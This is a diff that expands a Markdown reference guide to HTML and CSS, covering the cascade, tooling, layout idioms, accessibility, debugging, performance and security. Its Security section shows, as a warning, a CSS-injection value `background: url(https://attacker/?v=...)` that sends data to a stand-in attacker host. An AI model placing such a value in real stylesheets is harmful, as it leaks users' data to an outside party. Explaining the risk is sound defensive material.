@@ -4,22 +4,51 @@
 
 | Fact | Value |
 |---|---|
-| Paradigm / type system | Declarative markup + cascade. No type system: values are validated per-property at parse time, structure only by the validator |
-| Runtime or VM | The browser engine (Blink, Gecko, WebKit). No VM, no compile step — text is parsed and rendered |
-| Package and build tool | npm + Vite; PostCSS or Lightning CSS for transforms |
-| Test runner | Playwright (real browser); Vitest + Testing Library for DOM units |
-| Linter | stylelint (CSS), html-validate (HTML), eslint-plugin-jsx-a11y (a11y) |
-| Formatter | Prettier |
-| Debugger | Browser DevTools — Elements, Computed, Layout, Network |
-| Profiler | DevTools Performance panel; Lighthouse for lab metrics, CrUX for field data |
+| Paradigm / type system | Declarative markup plus a cascade. No type system: every declaration is checked against the property's value grammar at parse time and dropped silently if invalid; HTML structure is checked against a content model, not a type |
+| Runtime or VM | The browser engine — Blink (Chromium), Gecko (Firefox), WebKit (Safari). No bytecode, no compile step: text is tokenised, parsed and rendered |
+| Package and build tool | npm plus Vite; PostCSS or Lightning CSS for transforms; no build step is required to ship a page |
+| Test runner | Playwright or WebdriverIO against a real engine; Vitest plus Testing Library for DOM units in jsdom or happy-dom |
+| Linter | stylelint (CSS), html-validate (HTML), eslint-plugin-jsx-a11y or axe-core for accessibility |
+| Formatter | Prettier — the only widely agreed CSS/HTML formatting, and it is not configurable in the ways people want |
+| Debugger | Browser DevTools: Elements, Styles, Computed, Layout, Network, Rendering, Accessibility pane |
+| Profiler | DevTools Performance panel with CPU throttling; Lighthouse for a lab score, CrUX for field data |
+| Standards body | WHATWG (HTML Living Standard), W3C CSSWG (CSS specs published as numbered modules), W3C WAI (WCAG) |
+| Release cadence | Evergreen: Chromium every 4 weeks, Firefox every 4 weeks, Safari roughly every 6-9 weeks tied to an OS release. No version to pin |
+| Compatibility signal | Baseline (web-platform-dx) — "newly available" and "widely available" dates per feature; caniuse for engine-level gaps |
+| Where it is used | Every web UI, most desktop shells (Electron, Tauri, WebView2), email (a decade-old subset), embedded kiosks, print via the same markup |
 
 ## Snapshot
 
-CSS has no type system and no error channel: an unknown property or an invalid value is dropped at parse time, so a typo makes a whole declaration vanish while the page keeps rendering. The cascade is the closest thing to semantics — specificity, source order, layer order and importance decide a winner for every property, and the engine will never report that two rules disagreed. HTML is parsed by an error-tolerant algorithm defined in the spec — bad nesting is silently restructured rather than rejected, which is why "it validates" and "it works" are different questions. Memory is the GC'd DOM plus a style engine that recomputes, lays out and paints; the main thread is single-threaded with an event loop, while CSS transitions, `transform`/`opacity` animations and scrolling can run on the compositor off the main thread. Nothing is built: files are served as text, and a bundler only concatenates and minifies. Today it is every web UI, most desktop app shells (Electron, Tauri) and email — where the target is not a modern engine but a decade-old, table-based subset.
+CSS has no error channel. An unknown property or an invalid value is dropped during parsing, so a typo deletes one declaration and the page keeps rendering; the only report you get is a stylelint message or a greyed-out line in DevTools. That single design decision explains most CSS debugging: you are never told that two rules disagreed, only that some value won. The cascade decides the winner for every property — origin and importance first, then cascade layer, then specificity, then source order — and it is deterministic, so "the CSS is random" always means "I have not read the cascade order".
+
+HTML is parsed by an error-tolerant algorithm from the WHATWG Living Standard. Bad nesting is restructured, not rejected: a `<div>` inside a `<p>` closes the paragraph, a `<table>` row outside a `<tr>` is foster-parented before the table, a stray `</div>` is ignored. That is why "it validates" and "it works" are different questions, and why the DOM in DevTools sometimes does not match the source you wrote. Content models are the closest thing HTML has to a type system, enforced only by a validator.
+
+Memory is the garbage-collected DOM plus a style engine that recomputes, lays out and paints. The main thread is single-threaded with an event loop shared by HTML, CSS and JavaScript, so a long script delays layout and paint too. Work can leave the main thread: CSS transitions and animations of `transform`, `opacity` and `filter` run on the compositor, scrolling and some effects run there too, and Web Workers take JavaScript off-thread but cannot touch the DOM.
+
+Nothing is built: files are served as text, and a bundler only concatenates and minifies what the browser would have fetched anyway, which is why the useful measurement is transfer bytes over the wire rather than source bytes on disk.
+
+## Language tour
+
+Two grammars, and it helps to hold them separately in your head.
+
+HTML: a tokenizer (data, tag open, attribute name/value, comment, RCDATA for `<title>` and `<textarea>`) feeding a tree builder with insertion modes (`initial`, `in head`, `in body`, `in table`, `in select`, `after body`). The insertion modes are why `<tr>` alone on a page becomes a whole table — the tree builder synthesises the missing `html`, `head`, `body`, `table` and `tbody`. The "adoption agency algorithm" handles misnested formatting elements such as `<b><i></b></i>`. Void elements (`br`, `img`, `input`, `meta`, `link`) never have children.
+
+CSS: a stylesheet is a list of rules. Each rule is a selector list plus a declaration block; each declaration is a property and a value that must match that property's grammar, which is written in the specs as `<length>`, `<color>`, `<time>`, `<custom-ident>`, `<length-percentage>`. `calc()` accepts mixed units and resolves at used-value time; `min()`, `max()` and `clamp()` compose it. A declaration with a syntax error is dropped to the next semicolon; a selector with a syntax error drops the whole rule in CSS (but only that rule — `@supports` and selector lists with one invalid entry used to drop everything, which is exactly what `:is()` and `:where()` fixed by being forgiving).
+
+The cascade, in the order the engine applies it:
+
+1. Origin and importance: transition declarations, user-agent important, user important, author important, animations, author normal, user normal, user-agent normal.
+2. Cascade layer, within the same origin and importance band. Later layers win for normal declarations; for `!important` the order inverts, so the *earliest* layer wins.
+3. Specificity per selector as a three-part tuple: ids, then classes/attributes/pseudo-classes, then types/pseudo-elements. `:where()` contributes zero; `:is()`, `:not()` and `:has()` contribute their most specific argument's.
+4. Source order — the last one wins, which is why a stylesheet's import order matters more than its contents.
+
+Then, per element, inheritance and the `initial` / `inherit` / `unset` / `revert` / `revert-layer` keywords resolve anything the cascade did not set directly. `revert-layer` is the one that matters when you are undoing a reset from inside a later layer.
+
+Values that need registration: a custom property is an untyped token stream until `@property` gives it a `syntax`, an `initial-value` and `inherits`. Registration is what makes it animatable and what makes an invalid value fall back to the initial value instead of poisoning every consumer.
 
 ## Project structure
 
-```
+```text
 my-site/
 ├── index.html            # one <h1>, one <main>, landmarks in document order
 ├── about.html
@@ -41,7 +70,9 @@ my-site/
 └── package.json
 ```
 
-Beginners most often put styles in `<style>` blocks and `style="..."` attributes, where nothing can find or override them, and page-specific rules inside a shared component file, which is how a stylesheet acquires knowledge of one page. Assets get committed next to the code that references them (`css/hero.jpg`) instead of under `assets/`, so the build cannot rewrite or hash them. Print and email styles get mixed into the screen stylesheet, where every later rule has to fight them, instead of living in their own media block or file.
+The folder names matter less than the dependency direction: tokens know nothing, base knows tokens, layout knows tokens, components know tokens and never know a page, pages assemble components. When a component file starts containing `body.home-page .card`, the direction has been violated and the file will be deleted by whoever next has to change the homepage.
+
+The placement errors that cost the most time: styles in `<style>` blocks and `style="..."` attributes, where nothing can find, lint or override them and a CSP without `unsafe-inline` will refuse them; page-specific rules inside a shared component file; assets committed next to the code that references them (`css/hero.jpg`) instead of under `assets/`, so the build cannot hash or optimise them; print styles mixed into the screen stylesheet; and `@import` chains, each one a serial round trip before the first pixel can paint.
 
 ## Toolchain
 
@@ -53,11 +84,12 @@ cd my-site && npm install
 # run / build / preview
 npm run dev                      # http://localhost:5173 with HMR
 npm run build                    # -> dist/
-npx vite preview                 # serve dist/ as built
+npx vite preview                 # serve dist/ as built (port 4173)
 npx serve dist                   # plain static server, no transforms
+```
 
-# lint and format (stylelint needs .stylelintrc.json with
-# {"extends": "stylelint-config-standard"} or it exits with a config error)
+```bash
+# lint and format (stylelint needs a config or it exits with a config error)
 npm i -D stylelint stylelint-config-standard html-validate prettier
 npx stylelint "**/*.css" --fix
 npx html-validate "**/*.html"
@@ -67,15 +99,21 @@ npx prettier --write .
 # "type check": there is no type checker; validate values against the
 # property grammar instead
 npx csstree-validator css/            # one file or one directory
+```
 
+```bash
 # test
 npm i -D @playwright/test && npx playwright install
 npx playwright test
 npx playwright test --headed --debug        # step through in a real browser
+npx playwright test --trace on              # then: npx playwright show-trace trace.zip
 npx playwright screenshot --viewport-size=360,800 http://localhost:5173 shot.png
+```
 
+```bash
 # accessibility and performance
 npx lighthouse http://localhost:5173 --only-categories=accessibility,performance --view
+npx axe http://localhost:5173 --exit            # axe-core CLI, fails CI on violations
 
 # package: what actually ships over the wire
 npm run build
@@ -84,27 +122,189 @@ gzip -c dist/assets/*.css | wc -c       # transfer size, which is the number tha
 
 # verify the delivered artefact, not the dev server
 curl -sI http://localhost:4173/ | grep -iE 'content-security-policy|cache-control'
-curl -s http://localhost:4173/ | grep -c 'loading="lazy"'   # did the build keep the attribute
+```
 
+```bash
 # debug against a real browser, with a step-through inspector and a trace
 npx playwright open http://localhost:5173
-npx playwright test --trace on          # then: npx playwright show-trace trace.zip
+npx playwright codegen http://localhost:5173    # record a selector-stable test
 ```
+
+Vite is a dev-server and build wrapper, not a requirement: a static site that is four HTML files and one CSS file should be served by any static server and needs none of it. Reach for the bundler when you need hashed filenames for cache busting, a minifier, or a TypeScript/JSX step — not because a tutorial started that way.
 
 ## Idioms that matter
 
 - Set `box-sizing: border-box` on `*, *::before, *::after` first. With `content-box`, padding and border add to the declared width, so every width you calculate by hand is wrong by the padding.
 - Give a flex or grid child `min-width: 0` (or `min-height: 0`) when it must shrink. The default `min-width: auto` refuses to go below the content's intrinsic size, so long text overflows instead of wrapping.
 - Grid for two dimensions, flex for one, normal flow for prose. Forcing flex onto paragraphs breaks baseline alignment and hyphenation for no gain.
-- Use logical properties — `margin-inline`, `padding-block`, `inset-inline-start`. One stylesheet then works in RTL without a second override file.
-- Use `clamp()` for fluid type and spacing instead of a stack of media queries: fewer breakpoints, and no gaps between them.
-- Size by content and cap by maximum: `width: 100%; max-width: 60ch` survives every viewport; a fixed pixel width does not.
-- Keep specificity flat and single-class, and order concerns with `@layer` (reset < base < layout < components < utilities) instead of escalating selectors.
-- `:where()` has zero specificity — use it for resets so anything can override. `:is()` takes the specificity of its most specific argument.
-- Custom properties inherit, are not validated at parse time, and cannot be animated until registered with `@property` (which gives them a type and a default).
-- `!important` reverses layer order: for important declarations the *earlier* layer wins. That is why one `!important` in a reset beats all your component code.
+- Use logical properties — `margin-inline`, `padding-block`, `inset-inline-start`, `border-start-start-radius`. One stylesheet then works in RTL without a second override file.
+- Use `clamp()` for fluid type and spacing instead of a stack of media queries: fewer breakpoints and no gaps between them. `font-size: clamp(1rem, 0.9rem + 0.5vw, 1.25rem)` is the whole pattern.
+- Size by content and cap by maximum: `width: 100%; max-width: 60ch` survives every viewport; a fixed pixel width does not. `ch` is the right unit for measure, `rem` for spacing.
+- Keep specificity flat and single-class, and order concerns with `@layer` (reset, base, layout, components, utilities) instead of escalating selectors.
+- `:where()` has zero specificity — use it for resets so anything can override. `:is()` takes the specificity of its most specific argument, so `:is(#a, .b) .c` is expensive.
 - Use `aspect-ratio` with `object-fit` instead of the padding-top percentage hack; it reserves space before the image loads, which is what prevents layout shift.
-- Prefer semantic elements — `<button>`, `<label for>`, `<dialog>` — because keyboard handling, focus management and the accessibility tree come with them. A `div` with a click handler has none of that.
+- Prefer semantic elements — `<button>`, `<label for>`, `<dialog>`, `<details>` — because keyboard handling, focus management and the accessibility tree come with them. A `div` with a click handler has none of that and needs three attributes to fake one of them.
+- `:has()` lets a parent react to its children: `.card:has(img) { padding-block-start: 0 }`, `form:has(input:invalid) .hint { display: block }`. It removes a whole class of JavaScript that used to add a modifier class.
+- Container queries replace media queries for components. A card should respond to the width of its container, not of the viewport, because the same card sits in a sidebar and in a full-width hero.
+- `text-wrap: balance` on headings (limited to a handful of lines by the engine) and `text-wrap: pretty` on body copy remove orphan words without touching the markup; `color-mix()` and `oklch()` make a palette derivable instead of hand-picked: `color-mix(in oklch, var(--brand) 20%, white)`.
+- Custom properties inherit, are not validated at parse time, and cannot be animated until registered with `@property`.
+- Set `scroll-margin-top` on anything that is a link target, or a sticky header will cover the heading you just scrolled to.
+
+## Common tasks, with code
+
+A complete page that is semantic, keyboard-operable and needs no framework:
+
+```html
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Orders — Acme</title>
+  <link rel="stylesheet" href="/css/tokens.css">
+  <link rel="stylesheet" href="/css/app.css">
+  <script type="module" src="/js/main.js"></script>
+</head>
+<body>
+  <a class="skip-link" href="#main">Skip to content</a>
+  <nav aria-label="Primary">
+    <ul><li><a href="/orders" aria-current="page">Orders</a></li><li><a href="/invoices">Invoices</a></li></ul>
+  </nav>
+
+  <main id="main">
+    <h1>Orders</h1>
+    <button type="button" id="open-filters">Filters</button>
+    <dialog id="filters" aria-labelledby="filters-title">
+      <h2 id="filters-title">Filters</h2>
+      <form method="dialog">
+        <label for="status">Status</label>
+        <select id="status" name="status">
+          <option>Open</option><option>Paid</option><option>Cancelled</option>
+        </select>
+        <button value="apply">Apply</button>
+        <button value="cancel" formnovalidate>Cancel</button>
+      </form>
+    </dialog>
+  </main>
+</body>
+</html>
+```
+
+The `<dialog>` gets focus trapping, `Escape` to close, a backdrop and inertness of the rest of the page from `showModal()` — four behaviours you would otherwise write by hand and get wrong. `method="dialog"` closes it and sets `returnValue` to the clicked button's `value`.
+
+```js
+const dialog = document.getElementById('filters');
+document.getElementById('open-filters').addEventListener('click', () => dialog.showModal());
+dialog.addEventListener('close', () => {
+  if (dialog.returnValue === 'apply') applyFilters(new FormData(dialog.querySelector('form')));
+});
+```
+
+A card grid that is intrinsic, not breakpoint-driven:
+
+```css
+.grid {
+  display: grid;
+  gap: 1rem;
+  grid-template-columns: repeat(auto-fit, minmax(min(18rem, 100%), 1fr));
+}
+
+.card { container-type: inline-size; container-name: card; }
+
+.card__body { display: flex; flex-direction: column; gap: 0.5rem; }
+
+/* the card reacts to its own width, so it works in a sidebar and in a hero */
+@container card (min-width: 30rem) {
+  .card__body { flex-direction: row; align-items: center; }
+}
+```
+
+The `min(18rem, 100%)` inside `minmax` is the part people miss: without it, a viewport narrower than 18rem gets a horizontal scrollbar because the track cannot shrink below its minimum.
+
+Cascade layers, in the order they should be declared — first line of the first stylesheet:
+
+```css
+@layer reset, base, layout, components, utilities;
+
+@layer reset {
+  *, *::before, *::after { box-sizing: border-box; }
+  :where(body, h1, h2, h3, p, ul, figure, blockquote) { margin: 0; }
+  :where(img, picture, svg) { display: block; max-width: 100%; }
+}
+
+@layer base {
+  :root { color-scheme: light dark; --measure: 62ch; }
+  body {
+    font-family: system-ui, sans-serif;
+    line-height: 1.5;
+    background: light-dark(oklch(99% 0 0), oklch(18% 0.02 265));
+    color: light-dark(oklch(20% 0 0), oklch(96% 0 0));
+  }
+  :focus-visible { outline: 3px solid oklch(60% 0.2 250); outline-offset: 2px; }
+}
+
+@layer components {
+  .card { border-radius: 0.75rem; background: color-mix(in oklch, currentColor 6%, transparent); }
+}
+
+@layer utilities {
+  .visually-hidden {
+    position: absolute; width: 1px; height: 1px;
+    clip-path: inset(50%); overflow: hidden; white-space: nowrap;
+  }
+}
+```
+
+Note that `@layer` order is set by the first declaration of the names, not by the order the blocks appear — which is the point: you can put `@layer components { ... }` in any file and it still loses to `utilities`.
+
+Respecting motion preference without deleting the animation is a four-declaration block: `@media (prefers-reduced-motion: reduce)` setting `animation-duration: 0.01ms !important`, `animation-iteration-count: 1 !important`, `transition-duration: 0.01ms !important` and `scroll-behavior: auto !important` on `*, *::before, *::after`. This is the one place the `!important` is legitimate, because it must beat every component's own timing.
+
+A Playwright test that catches the defects static review misses:
+
+```js
+import { test, expect } from '@playwright/test';
+
+for (const path of ['/', '/orders']) {
+  test(`${path} has no horizontal overflow at 360px`, async ({ page }) => {
+    await page.setViewportSize({ width: 360, height: 800 });
+    await page.goto(path);
+    const overflow = await page.evaluate(() =>
+      document.documentElement.scrollWidth - document.documentElement.clientWidth);
+    expect(overflow).toBeLessThanOrEqual(1);   // 1px of rounding is tolerated
+  });
+}
+
+test('dialog is keyboard-dismissable', async ({ page }) => {
+  await page.goto('/orders');
+  await page.getByRole('button', { name: 'Filters' }).click();
+  await expect(page.getByRole('dialog')).toBeVisible();
+  await page.keyboard.press('Escape');
+  await expect(page.getByRole('dialog')).toBeHidden();
+});
+```
+
+## Layout and the cascade in practice
+
+Which layout mode applies: normal flow for prose; flexbox for one axis with content-sized children (`gap` works, `margin: auto` on a child absorbs free space); grid for two axes, overlap, named lines and areas, with `subgrid` letting a card's rows align to its siblings' rows; absolute positioning for overlays and decoration only; float only for wrapping text around a figure.
+
+The three classic failures and what the engine is actually doing: a flex child with long content refuses to shrink because `min-width: auto` resolves to the content's min-content size; a `height: 100%` collapses because the parent's height is `auto` and percentage heights need a definite parent; margins collapse between adjacent blocks (but not inside a flex or grid container, and not across a border or padding) so the visual gap is the larger of the two, not the sum.
+
+Worth knowing by name: `aspect-ratio` for media boxes, `object-fit: cover` instead of background-image hacks, `inset: 0` for full-bleed overlays, `position: sticky` with a `top` value and no `overflow: hidden` on any ancestor, `gap` in flexbox, `place-items`, `minmax()`, and `auto-fit` versus `auto-fill` (`auto-fit` collapses empty tracks so items stretch; `auto-fill` keeps them, leaving empty columns).
+
+Viewport units: `svh` is the small viewport (browser chrome visible), `lvh` the large, `dvh` the dynamic one that changes as chrome animates and therefore re-lays-out during scroll on some engines. `100vh` on a phone puts content under the address bar; `min-height: 100svh` is usually the right compromise for a full-screen hero.
+
+## Accessibility basics
+
+Four things account for most real failures:
+
+1. Every control has an accessible name. A `<button>` with text has one free; an icon-only button needs `aria-label="Close"`. An `<input>` needs `<label for="id">`, a wrapping `<label>`, or `aria-label`. A placeholder is not a label — it disappears on input and fails contrast.
+2. Focus is visible and in a sensible order. Never set `outline: none` without a replacement. Tab order follows DOM order, so a CSS reorder (`order`, `row-reverse`, `position: absolute`) that disagrees with the DOM produces a keyboard experience nobody can use.
+3. Meaning is not carried by colour, position or sound alone. An error needs text or an icon as well as red.
+4. Structure is exposed: one `<h1>`, headings in order, landmarks so a screen-reader user can jump, `<table>` with `<caption>` and `scope="col"`, and a correct `<html lang>` for pronunciation.
+
+WCAG 2.2 (W3C Recommendation, October 2023) added criteria that show up in review: 2.4.11 Focus Not Obscured (a sticky header must not cover the focused element — `scroll-padding-top` on the scroll container), 2.5.7 Dragging Movements (a slider must have a non-drag alternative), 2.5.8 Target Size Minimum (24 by 24 CSS pixels, with exceptions for inline links and spacing), 3.3.7 Redundant Entry, and 3.3.8 Accessible Authentication (no cognitive test such as transcribing a code, with a paste-allowed password field as the usual fix). Contrast remains 4.5:1 for body text and 3:1 for large text (24 px, or 18.66 px bold) and for UI component boundaries.
+
+Dynamic content needs a live region: `aria-live="polite"` for a cart count or a status message, `role="status"` as the shorthand, `aria-live="assertive"` only for errors that block progress. A route change in a single-page app should move focus to the new `<h1>` or announce the new page title, or a screen-reader user gets silence after every click. `inert` on background content is what `<dialog>`'s `showModal()` applies for you; applying it by hand is how you get a modal that keyboard users can tab out of.
 
 ## Top defects
 
@@ -117,32 +317,38 @@ npx playwright test --trace on          # then: npx playwright show-trace trace.
 | Fixed height on a text container | Text clipped, or overflows at other widths | `min-height`, never `height` |
 | `<button>` inside a `<form>` with no `type` | Clicking reloads the page and loses state | `type="button"` unless it submits |
 | Specificity war | Rules "not applying"; `!important` spreading | Flat single-class selectors, `@layer` |
-| `z-index` ignored | Element stays behind despite 9999 | Position the element, or note that an ancestor `transform`/`filter` made a stacking context |
-| Margin collapse | Unexplained gaps between blocks | Padding, `display: flow-root`, or flex/grid parent |
+| `z-index` ignored | Element stays behind despite 9999 | Position the element, or note that an ancestor `transform`/`filter`/`opacity` made a stacking context |
+| Margin collapse | Unexplained gaps between blocks | Padding, `display: flow-root`, or a flex/grid parent |
 | Long unbroken string (URL, token, ID) | Horizontal scroll that no width fixes | `overflow-wrap: anywhere` on the container |
 | Images with no `width`/`height` | Content jumps as images load (CLS) | Attributes or `aspect-ratio` |
-| Missing `alt`, unlabelled inputs | Screen readers announce nothing; clicking a label misses | `alt` (or `alt=""`), `<label for>` |
+| Missing `alt`, unlabelled inputs | Screen readers announce nothing; clicking a label misses | `alt` (or `alt=""` for decorative), `<label for>` |
 | `outline: none` on `:focus` | Keyboard users cannot see where they are | `:focus-visible` with a visible ring |
 | Colour as the only signal | Error/success indistinguishable to colour-blind users | Add text or an icon; check 4.5:1 |
 | `position: fixed` moves under a `transform` ancestor | Modal drifts, backdrop misaligned | Render it outside the transformed subtree, or use `<dialog>` |
-| `100vh` on mobile | Content sits under the browser chrome | `100dvh` |
+| `100vh` on mobile | Content sits under the browser chrome | `100dvh` or `100svh` |
 | Late-loading webfont | Invisible or reflowing text | `font-display: swap`, preload the one face above the fold |
 | Absolute positioning used for layout | Overlap appears at a width you never tested | Flex/grid for relationships, `inset` only for overlays |
+| Click handler on a `<div>` | No keyboard activation, no role, no focus | Use `<button>`; a `role="button"` also needs `tabindex` and `keydown` for Enter and Space |
+| Duplicate `id` | `label for`, `aria-labelledby` and `getElementById` hit the wrong node | Unique ids; classes for styling |
 
 ## Debugging
 
-Attach by opening DevTools (F12 / Cmd-Opt-I) on the live page; for a scripted session, `npx playwright test --debug` opens the inspector and a step-through timeline, and `npx playwright show-trace trace.zip` replays network, DOM snapshots and console. CSS has no stack trace: the substitute is the Styles pane's "Inherited from" chain plus the Computed pane, which shows the winning value and links back to the rule that set it.
+Attach by opening DevTools (F12 or Cmd-Opt-I) on the live page; for a scripted session, `npx playwright test --debug` opens the inspector with a step-through timeline, and `npx playwright show-trace trace.zip` replays network, DOM snapshots and console.
 
-- `getComputedStyle($0).getPropertyValue('display')` — the value that actually won for the selected element (`$0` is the Elements selection).
-- `$0.matches('.card')` and `$0.closest('section')` — confirm the selector you wrote matches this node.
-- In the Styles pane, toggle declarations off one at a time; faster and more certain than reading 400 lines.
-- Layout pane → grid/flex overlay: shows tracks, gaps and line names on the page.
-- `* { outline: 1px solid red }` pasted in the console stylesheet finds the element causing horizontal scroll in seconds.
-- Force states with the `:hov` checkbox to debug `:hover`, `:focus-visible` and `:active` styling without holding a key.
-- `document.documentElement.scrollWidth > document.documentElement.clientWidth` confirms real overflow before you hunt for it.
-- Check the device toolbar at a narrow width before believing a layout bug is a CSS bug — most "elements overlap" reports come from a viewport the author never opened.
+CSS has no stack trace. The substitutes, in order of usefulness: the Styles pane lists every matching rule with the losers struck through and the winner on top; "Inherited from" plus the Computed pane show where an inherited value came from and link back to the rule that set it; toggling declarations off one at a time beats reading 400 lines; the Layout pane overlays grid tracks, gaps and line names; the `:hov` checkboxes force `:hover`, `:focus-visible` and `:active` without holding a key; the Accessibility pane gives the computed role, name and description, which is the fastest way to see a broken label; the Rendering drawer has paint flashing, layout-shift regions and "Emulate prefers-reduced-motion", the only practical way to test that query.
 
-Three tells that identify the usual culprit: the rule is present in Styles but struck through, so a later duplicate or a higher-specificity selector won — the winner is listed above it. The page scrolls sideways but nothing looks wide — an unbroken string, or a flex child with `min-width: auto`. A `z-index` has no effect at all — the element is not positioned and not a flex/grid item, so `z-index` does not apply to it.
+Console one-liners that pay for themselves:
+
+```js
+getComputedStyle($0).getPropertyValue('display');   // the value that won for the selected element
+$0.matches('.card');                                 // did the selector you wrote actually match
+document.documentElement.scrollWidth > document.documentElement.clientWidth;  // real overflow?
+[...document.querySelectorAll('*')].filter(el => el.scrollWidth > el.clientWidth);  // who is overflowing
+[...document.querySelectorAll('[id]')].map(el => el.id)
+  .filter((id, i, all) => all.indexOf(id) !== i);     // duplicate ids
+```
+
+The tells that identify the usual culprit. The rule is present in Styles but struck through, so a later duplicate or a higher-specificity selector won — the winner is listed above it. The page scrolls sideways but nothing looks wide — an unbroken string, or a flex child with `min-width: auto`. A `z-index` has no effect at all — the element is not positioned and not a flex/grid item, so `z-index` does not apply, or an ancestor created a stacking context with `transform`, `filter`, `will-change` or `contain`. A style "works in the browser but not on the phone" — a `@media` query with a range syntax the target engine does not support, or a device toolbar that is not actually emulating the CSS pixel ratio.
 
 ## Error decoder
 
@@ -151,40 +357,41 @@ Three tells that identify the usual culprit: the rule is present in Styles but s
 | `Refused to apply style ... MIME type ('text/html')` | The CSS path is wrong and the server returned the 404 page | Fix the path and the case; check the Network tab for a 404 |
 | `Uncaught SyntaxError: Unexpected token '<'` | A `<script src>` points at HTML, not JS | Correct the `src`, or the build output path |
 | `Mixed Content: requested an insecure resource` | HTTPS page loading `http://` assets | Use `https://` or a protocol-relative path |
-| `blocked by CORS policy: No 'Access-Control-Allow-Origin'` | Font/image/module fetched cross-origin without a header | Serve from the same origin, or add the header server-side |
-| `Refused to load ... violates the Content Security Policy` | A CSP directive blocks the resource | Add a nonce/hash or widen the directive narrowly |
+| `blocked by CORS policy: No 'Access-Control-Allow-Origin'` | Font, image or module fetched cross-origin without a header | Serve from the same origin, or add the header server-side |
+| `Refused to load ... violates the Content Security Policy` | A CSP directive blocks the resource | Add a nonce or hash, or widen the directive narrowly |
 | `[Violation] 'click' handler took 240ms` | A long task blocking the main thread | Break the work up, or move it to a worker |
 | `[DOM] Found 2 elements with non-unique id` | Duplicate `id`, so `label for`, `aria-*` and `getElementById` hit the wrong node | Make ids unique; use classes for styling |
 | `An invalid form control with name='x' is not focusable` | A hidden or `display:none` field is `required`, so submit is blocked silently | Drop `required`, or hide with a technique that keeps it focusable |
 | `stylelint: Unexpected unknown property "colr"` | Typo the browser silently drops | Fix the property name |
 | `html-validate: <div> is not permitted as child of <ul>` | Invalid content model, restructured by the parser | Use `<li>`, or change the parent |
-| `html-validate: Attribute "for" refers to a non-existent ID` | Broken label association | Correct the `for` value |
 | `The resource ... was preloaded using link preload but not used` | Preload hint for something the page never uses | Remove the preload; it competes for bandwidth |
 | `Font from origin ... has been blocked ... CORS` | Webfont fetched cross-origin without CORS headers | Serve fonts from the same origin or add `Access-Control-Allow-Origin` |
 | `Failed to execute 'appendChild' on 'Node'` | The parent is `null` — the script ran before the element existed | Move the script to the end, use `defer`, or wait for `DOMContentLoaded` |
 
 ## Performance
 
-The cost is network first (bytes, then round trips, then render-blocking requests), then layout and paint, then main-thread JavaScript. Measure with Lighthouse for the lab number and CrUX for what real users get, then reproduce in the Performance panel with CPU throttling at 4x — an unthrottled profile of a fast machine hides almost every real problem. If layout dominates the flame chart, look for forced synchronous layout from interleaved reads and writes before touching a single declaration.
+The cost is network first (bytes, then round trips, then render-blocking requests), then layout and paint, then main-thread JavaScript. Measure with Lighthouse for the lab number and CrUX for what real users get, then reproduce in the Performance panel with CPU throttling at 4x — an unthrottled profile of a fast machine hides almost every real problem.
+
+The three Core Web Vitals and what moves them: LCP is dominated by the hero image or the render-blocking stylesheet; INP by long tasks on the main thread; CLS by images and embeds without dimensions and by fonts that swap. TTFB is worth reading too, because no amount of CSS fixes a slow server.
 
 1. Ship less. Unused CSS is routinely more than half the stylesheet; split per page or purge, and check the coverage view in DevTools.
 2. Inline critical CSS for the first viewport, defer the rest, and never chain `@import` — each one is a serial round trip.
-3. Images: correct intrinsic size via `srcset`/`sizes`, AVIF or WebP, `loading="lazy"` below the fold, and explicit dimensions so nothing shifts.
-4. Fonts: subset to the glyphs used, `woff2`, `font-display: swap`, preload only the face above the fold.
-5. Stop layout thrash in JS: read all geometry first, then write; interleaved `offsetHeight` reads after style writes force a synchronous layout each time.
+3. Images: correct intrinsic size via `srcset`/`sizes`, AVIF or WebP, `loading="lazy"` below the fold, `fetchpriority="high"` on the LCP image only, and explicit dimensions so nothing shifts.
+4. Fonts: subset to the glyphs used, `woff2`, `font-display: swap`, preload only the face above the fold, and `size-adjust` to match the fallback metrics.
+5. Stop layout thrash in JS: read all geometry first, then write. Interleaved `offsetHeight` reads after style writes force a synchronous layout each time.
 6. Animate only `transform` and `opacity` — they are compositor-only. Animating `width`, `top`, `height` or `box-shadow` runs layout or paint on every frame.
 7. `content-visibility: auto` with `contain-intrinsic-size` on long lists skips rendering of offscreen sections.
 8. Add `contain: layout paint` to self-contained widgets so style and layout work stays inside them.
 
-A common waste of time is optimising selector performance — "deep selectors are slow" — on a modern engine that matches right to left and treats selector cost as noise beside network and layout. Minifying a 12 KB stylesheet or hand-ordering properties for the parser is the same category of work, and so is pre-emptively adding `will-change` everywhere: it promotes layers, which raises memory and paint cost instead of lowering it.
+A common waste of time is optimising selector performance — "deep selectors are slow" — on a modern engine that matches right to left and treats selector cost as noise beside network and layout. Minifying a 12 KB stylesheet, hand-ordering properties for the parser, or pre-emptively adding `will-change` everywhere are the same category of work: `will-change` promotes layers, which raises memory and paint cost instead of lowering it. The other reliable waste is optimising a lab score: a 100 on Lighthouse with a 6-second TTFB on real devices is a worse page than a 92 with a fast server.
 
 ## Security
 
 - **`innerHTML` with untrusted data** is the standard XSS entry point. Use `textContent`, and a maintained sanitizer only when HTML genuinely must be preserved; enable Trusted Types so the assignment cannot happen at all.
-- **No Content-Security-Policy** lets any injected string execute. Ship a policy with nonces or hashes and no `unsafe-inline`; a CSP is the difference between a reflected string and a breach.
+- **No Content-Security-Policy** lets any injected string execute. Ship a policy with nonces or hashes and no `unsafe-inline`; a CSP is the difference between a reflected string and a breach. Remember that an inline `style="..."` attribute needs `style-src 'unsafe-inline'` or a hash — which is one more reason styles belong in a stylesheet.
 - **Third-party CSS or JS from a CDN without `integrity`** is a supply-chain hole — whoever controls the CDN controls your origin. Add Subresource Integrity plus `crossorigin`, or self-host.
-- **`target="_blank"` without `rel="noopener"`** lets the opened page rewrite yours through `window.opener`. Modern browsers imply it, but state it for older ones and for `noopener`'s siblings `noreferrer`.
-- **CSS injection from user-controlled style values** is real exfiltration: a `background: url(https://attacker/?v=…)` or an injected `@import` leaks data and can restyle a login form. Never interpolate user input into a stylesheet; restrict it to a validated allowlist of tokens.
+- **`target="_blank"` without `rel="noopener"`** lets the opened page rewrite yours through `window.opener`. Modern browsers imply it, but state it for older ones and for `noopener`'s sibling `noreferrer`.
+- **CSS injection from user-controlled style values** is real exfiltration: a `background: url(https://attacker/?v=...)` or an injected `@import` leaks data and can restyle a login form. Never interpolate user input into a stylesheet; restrict it to a validated allowlist of tokens.
